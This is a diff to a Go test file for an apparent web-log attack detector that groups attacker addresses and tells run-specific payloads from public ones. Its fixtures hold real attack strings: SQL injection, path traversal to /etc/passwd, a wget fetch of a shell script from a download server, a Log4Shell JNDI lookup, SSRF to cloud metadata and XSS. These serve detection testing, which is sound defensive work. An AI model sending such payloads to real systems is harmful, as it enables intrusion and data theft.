@@ -114,7 +114,8 @@ func TestSharedShellAcrossDays(t *testing.T) {
 }
 
 func TestSharedSpecificAttack(t *testing.T) {
-	const payload = "/search?q=%27%20OR%201%3D1--%20"
+	// sqlmap marks its payloads with a token generated for each run.
+	const payload = "/search?q=%27%20AND%200x71786a7a71%3D0x71786a7a71--%20"
 	sqli := []string{"sqli"}
 	two := []visitRow{{"198.51.100.4", 0, payload, 404, sqli}, {"203.0.113.9", 3 * 24 * time.Hour, payload, 200, sqli}}
 	if g := groupsOf(runVisits(two), "SHARED-ATTACK"); len(g) != 1 || len(g[0].Addresses) != 2 || g[0].Severity != medium {
@@ -128,9 +129,31 @@ func TestSharedSpecificAttack(t *testing.T) {
 		"no success":    {{"198.51.100.4", 0, payload, 404, sqli}, {"203.0.113.9", time.Hour, payload, 403, sqli}},
 		"a campaign":    campaign,
 		"a short query": {{"198.51.100.4", 0, "/a?q=%27--", 200, sqli}, {"203.0.113.9", time.Hour, "/a?q=%27--", 200, sqli}},
+		// Unrelated scanners send the same public payloads.
+		"a public payload": {{"198.51.100.4", 0, "/products/357?file=../../../../etc/passwd", 200, []string{"path-traversal"}},
+			{"203.0.113.9", 24 * time.Hour, "/products/357?file=../../../../etc/passwd", 200, []string{"path-traversal"}}},
 	} {
 		if g := groupsOf(runVisits(rows), "SHARED-ATTACK"); len(g) != 0 {
 			t.Errorf("%s: %+v", name, g)
+		}
+	}
+}
+
+func TestSpecificPayload(t *testing.T) {
+	for target, want := range map[string]bool{
+		"/x?cmd=wget%20http%3A%2F%2F45.61.137.9%2Fbins.sh":          true,  // a download server
+		"/x?u=${jndi:ldap://k3x9q2w7zz1m4p8r6t0v.oast.example/a}":   true,  // an out-of-band host
+		"/search?q=%27%20AND%200x71786a7a71%3D0x71786a7a71--%20":    true,  // a per-run marker
+		"/products/357?file=../../../../etc/passwd":                 false, // a public payload
+		"/search?q=%27%20OR%201%3D1--%20":                           false,
+		"/proxy?url=http://169.254.169.254/latest/meta-data/":       false, // the cloud metadata address
+		"/proxy?url=http://127.0.0.1:8080/admin":                    false,
+		"/x?q=%3Cscript%3Ealert(document.domain)%3C/script%3E":      false,
+		"/s/5f2b9c7e1a3d4b6c8e0f1a2b3c4d5e6f?file=../../etc/passwd": false, // a token in the path is the page
+	} {
+		path, query, _ := cut(target)
+		if got := specificPayload(path, query); got != want {
+			t.Errorf("%s: %v, want %v", target, got, want)
 		}
 	}
 }
